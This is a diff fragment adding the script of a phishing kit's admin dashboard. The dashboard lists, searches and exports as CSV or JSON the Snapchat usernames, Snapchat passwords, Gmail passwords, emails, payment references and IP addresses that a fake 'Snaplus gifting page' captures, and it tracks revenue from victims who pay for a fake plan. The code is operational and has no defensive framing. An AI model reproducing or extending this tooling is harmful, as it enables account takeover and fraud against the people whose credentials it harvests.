+        charts.userGrowth.data.datasets[0].data = getDailyData(data);
+        charts.userGrowth.update();
+      }
+      if (charts.revenue) {
+        charts.revenue.data.datasets[0].data = getRevenueData(data);
+        charts.revenue.update();
+      }
+      if (charts.plan) {
+        const planData = getPlanDistribution(data);
+        charts.plan.data.datasets[0].data = [planData.free, planData.paid];
+        charts.plan.update();
+      }
+      if (charts.peak) {
+        charts.peak.data.datasets[0].data = getPeakHours(data);
+        charts.peak.update();
+      }
+    }
+
+    function getDailyLabels() {
+      const labels = [];
+      const today = new Date();
+      for (let i = 6; i >= 0; i--) {
+        const d = new Date(today);
+        d.setDate(d.getDate() - i);
+        labels.push(d.toLocaleDateString('en-US', { month: 'short', day: 'numeric' }));
+      }
+      return labels;
+    }
+
+    function getDailyData(data) {
+      const values = [];
+      const today = new Date();
+      for (let i = 6; i >= 0; i--) {
+        const d = new Date(today);
+        d.setDate(d.getDate() - i);
+        const count = data.filter(e => {
+          const ed = new Date(e.receivedAt || e.time || e.timestamp);
+          return ed.toDateString() === d.toDateString();
+        }).length;
+        values.push(count);
+      }
+      return values;
+    }
+
+    function getRevenueData(data) {
+      const weekRevenue = [0,0,0,0,0,0,0];
+      data.forEach(e => {
+        if (e.plan === '1year') {
+          const d = new Date(e.receivedAt || e.time || e.timestamp);
+          const day = d.getDay();
+          weekRevenue[day] += 3500;
+        }
+      });
+      return weekRevenue;
+    }
+
+    function getPlanDistribution(data) {
+      const free = data.filter(e => e.plan === '1month' || !e.plan).length;
+      const paid = data.filter(e => e.plan === '1year').length;
+      return { free, paid };
+    }
+
+    function getPeakHours(data) {
+      const hours = Array(8).fill(0);
+      data.forEach(e => {
+        const d = new Date(e.receivedAt || e.time || e.timestamp);
+        const h = d.getHours();
+        const idx = Math.floor(h / 3);
+        if (idx < 8) hours[idx]++;
+      });
+      return hours;
+    }
+
+    // ===== RENDER =====
+    function renderCredentials() {
+      const searchTerm = document.getElementById('searchInput').value.toLowerCase().trim();
+      const filterPlan = document.getElementById('filterPlan').value;
+      const filterStatus = document.getElementById('filterStatus').value;
+      const sortBy = document.getElementById('sortBy').value;
+      const notes = JSON.parse(localStorage.getItem('snaplus_notes') || '{}');
+      const statuses = JSON.parse(localStorage.getItem('snaplus_statuses') || '{}');
+
+      let filtered = entries.filter((entry, index) => {
+        if (searchTerm) {
+          const searchable = [entry.username || '', entry.email || '', entry.paymentRef || '', entry.planName || ''].join(' ').toLowerCase();
+          if (!searchable.includes(searchTerm)) return false;
+        }
+        if (filterPlan === 'free' && entry.plan !== '1month') return false;
+        if (filterPlan === 'paid' && entry.plan !== '1year') return false;
+        const status = statuses[index] || 'active';
+        if (filterStatus === 'active' && status !== 'active') return false;
+        if (filterStatus === 'pending' && status !== 'pending') return false;
+        if (filterStatus === 'suspended' && status !== 'suspended') return false;
+        return true;
+      });
+
+      if (sortBy === 'newest') filtered = filtered.reverse();
+      else if (sortBy === 'alpha') filtered.sort((a, b) => (a.username || '').localeCompare(b.username || ''));
+
+      document.getElementById('showingCount').textContent = filtered.length;
+
+      const credList = document.getElementById('credList');
+      if (filtered.length === 0) {
+        credList.innerHTML = `<div class="no-results"><i class="fas fa-search"></i><p>No results found matching your search.</p></div>`;
+        return;
+      }
+
+      let html = '';
+      filtered.forEach((entry, idx) => {
+        const realIndex = entries.indexOf(entry);
+        const isYear = entry.plan === '1year';
+        const isFree = entry.plan === '1month' || !entry.plan;
+        const planTag = isYear ? 'year' : 'month';
+        const planLabel = isYear ? '💰 1 YEAR PAID (₦3,500)' : '🆓 1 Month FREE';
+        const hasRef = entry.paymentRef && entry.paymentRef !== 'N/A';
+        const note = notes[realIndex] || '';
+        const status = statuses[realIndex] || 'active';
+        const statusLabel = status === 'active' ? '✅ Active' : status === 'pending' ? '⏳ Pending' : '🚫 Suspended';
+        const email = entry.email || '';
+
+        html += `
+          <div class="cred-card">
+            <span class="entry-number">#${realIndex + 1}</span>
+            <div class="plan-tag ${planTag}">${planLabel}</div>
+            <span class="user-status ${status}">${statusLabel}</span>
+            <div class="cred-row">
+              <span class="cred-label"><i class="fas fa-user"></i> Username</span>
+              <span class="cred-value username" onclick="copyText(this)">${escapeHtml(entry.username || '—')}</span>
+            </div>
+            <div class="cred-row">
+              <span class="cred-label"><i class="fas fa-envelope"></i> Email</span>
+              <span class="cred-value email" onclick="copyText(this)">${escapeHtml(email || '—')}</span>
+              <div style="display: flex; gap: 4px;">
+                ${email ? `<button class="email-message-btn" onclick="openEmailModal('${escapeHtml(email)}', '${escapeHtml(entry.username || 'User')}')"><i class="fas fa-reply"></i></button>` : ''}
+                <button class="profile-view-btn" onclick="viewProfile(${realIndex})"><i class="fas fa-user"></i></button>
+              </div>
+            </div>
+            <div class="cred-row">
+              <span class="cred-label"><i class="fas fa-lock"></i> Snap Pass</span>
+              <span class="cred-value password" onclick="copyText(this)">${escapeHtml(entry.password || '—')}</span>
+            </div>
+            ${!isFree ? `
+              <div class="cred-row">
+                <span class="cred-label"><i class="fab fa-google" style="color: #ea4335;"></i> Gmail Pass</span>
+                <span class="cred-value gmail" onclick="copyText(this)">${escapeHtml(entry.gmailPassword || 'N/A')}</span>
+              </div>
+              <div class="cred-row">
+                <span class="cred-label"><i class="fas fa-receipt"></i> Payment Ref</span>
+                <span class="cred-value ref" onclick="copyText(this)">${escapeHtml(hasRef ? entry.paymentRef : 'N/A')}</span>
+              </div>
+            ` : ''}
+            <div class="cred-row">
+              <span class="cred-label"><i class="fas fa-tag"></i> Plan</span>
+              <span class="cred-value plan ${isFree ? 'free' : 'paid'}">${entry.planName || (isYear ? '1 Year (₦3,500)' : '1 Month (FREE)')}</span>
+            </div>
+            ${entry.ip ? `
+              <div class="cred-row">
+                <span class="cred-label"><i class="fas fa-map-marker-alt"></i> IP</span>
+                <span class="cred-value location">${entry.ip}</span>
+              </div>
+            ` : ''}
+            <div class="cred-notes">
+              <i class="fas fa-sticky-note" style="color: var(--text-muted); font-size: 12px;"></i>
+              <input type="text" id="note_${realIndex}" placeholder="Add a note..." value="${escapeHtml(note)}" onchange="saveNote(${realIndex})" />
+              <button class="note-save" onclick="saveNote(${realIndex})">Save</button>
+              <select onchange="updateStatus(${realIndex}, this.value)" style="background:var(--bg-hover);border:1px solid var(--border-color);border-radius:20px;padding:4px 10px;color:var(--text-secondary);font-size:10px;font-family:'Inter',sans-serif;outline:none;">
+                <option value="active" ${status === 'active' ? 'selected' : ''}>✅ Active</option>
+                <option value="pending" ${status === 'pending' ? 'selected' : ''}>⏳ Pending</option>
+                <option value="suspended" ${status === 'suspended' ? 'selected' : ''}>🚫 Suspended</option>
+              </select>
+              <label style="display:flex;align-items:center;gap:4px;margin-left:auto;">
+                <input type="checkbox" class="user-select" value="${realIndex}" onchange="updateSelectedCount()" />
+                <span style="color:var(--text-muted);font-size:9px;">Select</span>
+              </label>
+            </div>
+            <div class="cred-time"><i class="fas fa-clock"></i> ${entry.receivedTime || entry.time || 'Unknown time'}</div>
+          </div>
+        `;
+      });
+
+      credList.innerHTML = html;
+      document.getElementById('latestTime').textContent = entries.length > 0 ? (entries[entries.length - 1].receivedTime || entries[entries.length - 1].time || '—') : '—';
+      document.getElementById('lastUpdated').textContent = 'Updated: ' + new Date().toLocaleTimeString();
+      document.getElementById('sessionCount').textContent = entries.length + ' sessions';
+    }
+
+    // ===== NOTES & STATUS =====
+    window.saveNote = function(index) {
+      const input = document.getElementById(`note_${index}`);
+      if (!input) return;
+      const notes = JSON.parse(localStorage.getItem('snaplus_notes') || '{}');
+      notes[index] = input.value.trim();
+      localStorage.setItem('snaplus_notes', JSON.stringify(notes));
+      showToast('📝 Note saved!', 'success');
+      logActivity('Note Saved', `User #${index + 1}`);
+    };
+    window.updateStatus = function(index, value) {
+      const statuses = JSON.parse(localStorage.getItem('snaplus_statuses') || '{}');
+      statuses[index] = value;
+      localStorage.setItem('snaplus_statuses', JSON.stringify(statuses));
+      showToast(`🏷️ Status updated to ${value}`, 'info');
+      logActivity('Status Updated', `User #${index + 1} → ${value}`);
+      renderCredentials();
+    };
+
+    // ===== STATS =====
+    function updateStats(data) {
+      const total = data.length;
+      const free = data.filter(e => e.plan === '1month' || !e.plan).length;
+      const paid = data.filter(e => e.plan === '1year').length;
+      const revenue = paid * 3500;
+      const today = new Date().toDateString();
+      const todayUsers = data.filter(e => {
+        const d = new Date(e.receivedAt || e.time || e.timestamp);
+        return d.toDateString() === today;
+      }).length;
+      const oneHourAgo = Date.now() - 3600000;
+      const newUsers = data.filter(e => {
+        const d = new Date(e.receivedAt || e.time || e.timestamp);
+        return d.getTime() > oneHourAgo;
+      }).length;
+
+      document.getElementById('totalUsers').textContent = total;
+      document.getElementById('freeUsers').textContent = free;
+      document.getElementById('paidUsers').textContent = paid;
+      document.getElementById('totalRevenue').textContent = '₦' + revenue.toLocaleString();
+      document.getElementById('todayUsers').textContent = todayUsers;
+      document.getElementById('newUsers').textContent = newUsers;
+
+      document.getElementById('planStats').innerHTML = `
+        <span class="plan-badge-mini free">🆓 ${free} Free</span>
+        <span class="plan-badge-mini paid">💰 ${paid} Paid</span>
+      `;
+
+      if (total > 0) {
+        document.getElementById('statusText').innerHTML = `<strong>✅ ${total} credentials captured</strong> · from Snaplus gifting page`;
+        document.getElementById('statusBox').querySelector('i').className = 'fas fa-check-circle';
+        document.getElementById('statusBox').querySelector('i').style.color = '#2ecc71';
+      } else {
+        document.getElementById('statusText').innerHTML = '<strong>⏳ Awaiting credentials</strong> · submit from Snaplus page';
+        document.getElementById('statusBox').querySelector('i').className = 'fas fa-info-circle';
+        document.getElementById('statusBox').querySelector('i').style.color = '#fffc00';
+      }
+    }
+
+    // ===== HELPERS =====
+    function escapeHtml(text) {
+      if (!text) return '—';
+      const div = document.createElement('div');
+      div.textContent = text;
+      return div.innerHTML;
+    }
+    window.copyText = function(el) {
+      const text = el.textContent;
+      if (text && text !== '—') {
+        navigator.clipboard.writeText(text).then(() => {
+          const orig = el.textContent, color = el.style.color;
+          el.textContent = '✓ copied!';
+          el.style.color = '#2ecc71';
+          el.classList.add('copied');
+          setTimeout(() => { el.textContent = orig; el.style.color = color; el.classList.remove('copied'); }, 1500);
+        }).catch(() => {});
+      }
+    };
+    window.copyAllData = function() {
+      const data = JSON.stringify(entries, null, 2);
+      navigator.clipboard.writeText(data).then(() => {
+        showToast('📋 All data copied to clipboard!', 'success');
+        logActivity('Copy All', 'All data copied');
+      }).catch(() => showToast('Failed to copy data', 'error'));
+    };
+    window.exportCSV = function() {
+      if (entries.length === 0) { showToast('No data to export!', 'warning'); return; }
+      const headers = ['#', 'Username', 'Email', 'Password', 'Gmail Password', 'Plan', 'Payment Ref', 'Time', 'IP'];
+      const rows = entries.map((e, i) => [i + 1, e.username || '', e.email || '', e.password || '', e.gmailPassword || 'N/A', e.planName || (e.plan === '1year' ? '1 Year' : '1 Month'), e.paymentRef || 'N/A', e.receivedTime || e.time || '', e.ip || '']);
+      let csv = headers.join(',') + '\n';
+      rows.forEach(row => { csv += row.map(c => `"${c.replace(/"/g, '""')}"`).join(',') + '\n'; });
+      const blob = new Blob([csv], { type: 'text/csv' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `snaplus_credentials_${new Date().toISOString().slice(0,10)}.csv`;
+      a.click();
+      URL.revokeObjectURL(url);
+      showToast('📊 CSV exported!', 'success');
+      logActivity('Export CSV', `${entries.length} users`);
+    };
+    window.exportJSON = function() {
+      if (entries.length === 0) { showToast('No data to export!', 'warning'); return; }
+      const blob = new Blob([JSON.stringify(entries, null, 2)], { type: 'application/json' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `snaplus_credentials_${new Date().toISOString().slice(0,10)}.json`;
+      a.click();
+      URL.revokeObjectURL(url);
+      showToast('📄 JSON exported!', 'success');
+      logActivity('Export JSON', `${entries.length} users`);
+    };
+    window.clearFilters = function() {
+      document.getElementById('searchInput').value = '';
+      document.getElementById('filterPlan').value = 'all';
+      document.getElementById('filterStatus').value = 'all';
+      document.getElementById('sortBy').value = 'newest';
+      renderCredentials();
+      showToast('🧹 Filters cleared', 'info');
+    };
+    window.refreshData = function() {
+      fetchSubmissions();
+      showToast('🔄 Data refreshed!', 'info');
+      logActivity('Refresh', 'Manual refresh');
+    };
+    window.clearAllData = function() {
+      if (confirm('⚠️ Delete ALL credentials? This cannot be undone!')) {
+        if (confirm('🔴 Really? This is permanent!')) {
+          localStorage.removeItem('snaplus_credentials');
+          localStorage.removeItem('snaplus_notes');
+          localStorage.removeItem('snaplus_statuses');
+          localStorage.removeItem('snaplus_activity');
+          localStorage.removeItem('lastUsername');
+          localStorage.removeItem('lastEmail');
+          localStorage.removeItem('lastPassword');
+          localStorage.removeItem('lastGmail');
+          localStorage.removeItem('lastPlan');
+          localStorage.removeItem('lastPaymentRef');
+          localStorage.removeItem('lastPaymentTime');
+          localStorage.removeItem('lastCaptureTime');
+          localStorage.removeItem('lastLocation');
+          localStorage.removeItem('screenshots');
+          localStorage.removeItem('push_notifications');
+          localStorage.removeItem('subadmins');
+          entries = [];
+          renderCredentials();
+          showToast('🗑️ All data cleared', 'error');
+          logActivity('Clear All', 'All data deleted');
+        }
+      }
+    };
+
+    // ===== UNLOCK =====
+    function unlockAdmin() {
+      const entered = document.getElementById('passwordInput').value.trim();
+      if (entered === CORRECT_PASSWORD) {
+        document.getElementById('passwordPrompt').style.display = 'none';
+        document.getElementById('credentialContent').classList.add('show');
+        document.getElementById('passwordError').classList.remove('show');
+        fetchSubmissions();
+        sessionStorage.setItem('adminUnlocked', 'true');
+        showToast('🔐 Admin unlocked!', 'success');
+        logActivity('Login', 'Admin logged in');
+        if (autoRefreshEnabled) startAutoRefresh();
+      } else {
+        document.getElementById('passwordError').classList.add('show');
+        document.getElementById('passwordInput').value = '';
+        document.getElementById('passwordInput').focus();
+        document.getElementById('passwordInput').style.borderColor = '#ff5e5e';
+        setTimeout(() => { document.getElementById('passwordInput').style.borderColor = ''; }, 1000);
+        showToast('❌ Incorrect password!', 'error');
+      }
+    }
+
+    window.logout = function() {
+      stopAutoRefresh();
+      sessionStorage.removeItem('adminUnlocked');
+      location.reload();
+    };
+
+    // ===== INIT =====
+    const passwordPrompt = document.getElementById('passwordPrompt');
+    const credentialContent = document.getElementById('credentialContent');
+
+    if (sessionStorage.getItem('adminUnlocked') === 'true') {
+      passwordPrompt.style.display = 'none';
+      credentialContent.classList.add('show');
+      fetchSubmissions();
+      setTimeout(() => {
+        initCharts();
+      }, 500);
+      if (autoRefreshEnabled) startAutoRefresh();
+    }
+
+    document.getElementById('unlockBtn').addEventListener('click', unlockAdmin);
+    document.getElementById('passwordInput').addEventListener('keydown', function(e) {
+      if (e.key === 'Enter') unlockAdmin();
+    });
+
+    setTimeout(() => {
+      if (passwordPrompt.style.display !== 'none') {
+        document.getElementById('passwordInput').focus();
+      }
+    }, 300);
+
+    document.getElementById('searchInput').addEventListener('input', renderCredentials);
+    document.getElementById('filterPlan').addEventListener('change', renderCredentials);
+    document.getElementById('filterStatus').addEventListener('change', renderCredentials);
+    document.getElementById('sortBy').addEventListener('change', renderCredentials);
+
+    setInterval(autoBackup, 120000);
+    setTimeout(autoBackup, 5000);
+
+    const savedLog = localStorage.getItem('snaplus_activity');
+    if (savedLog) activityLog = JSON.parse(savedLog);
+
+    console.log('📊 Ultimate Admin Panel v4.0 loaded');
+    console.log('🔐 Password: MALIKON2011');
+    console.log('📡 API: ' + API_URL);
+
+    if ('Notification' in window && Notification.permission === 'default') {
+      Notification.requestPermission();
+    }
+
+  })();
+</script>
+</body>
+</html>
